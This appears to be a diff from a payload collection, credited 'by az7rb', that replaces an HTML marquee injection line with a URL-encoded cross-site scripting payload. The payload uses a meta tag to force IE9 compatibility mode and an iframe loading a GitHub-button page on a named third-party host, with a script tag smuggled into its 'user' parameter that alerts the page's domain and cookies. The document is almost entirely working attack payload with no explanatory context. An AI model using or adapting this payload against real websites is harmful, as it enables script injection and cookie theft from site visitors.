@@ -1,3 +1,2 @@
 # by az7rb.
-
-<h1><marquee>HTML<br>HTML<br>HTML<br>HTML<br>HTML<br>HTML<br>&type=follow
+%3Cmeta%20http-equiv=%22X-UA-Compatible%22%20content=%22IE=9%22%3E%3Ciframe%20src=%27https://github.algolia.com/github-btn.html?%23%26user=yrdy%3Cscript%3Ealert(document.domain);alert(document.cookie);//%26type=follow%27%3E%3C/iframe%3E
